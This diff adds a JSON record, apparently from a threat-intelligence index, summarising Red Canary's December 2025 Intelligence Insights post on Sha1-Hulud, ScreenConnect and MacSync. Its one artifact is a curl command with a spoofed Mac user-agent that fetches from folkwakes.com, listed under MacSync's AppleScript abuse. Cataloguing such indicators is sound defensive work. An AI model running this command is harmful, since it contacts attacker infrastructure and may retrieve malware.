@@ -1,0 +1,21 @@
+{
+ "id": "2025-12-18-red-canary-intelligence-insights-december-2025",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: December 2025",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-december-2025/",
+ "published": "2025-12-18",
+ "summary": "Sha1-Hulud worms its way into the top 10, ScreenConnect and MacSync debut, and more in this month’s edition of Intelligence Insights",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -A Mac OS X 10_15_7 -fsSL folkwakes.com",
+   "program": "curl",
+   "section": "MacSync abuses AppleScript"
+  }
+ ]
+}
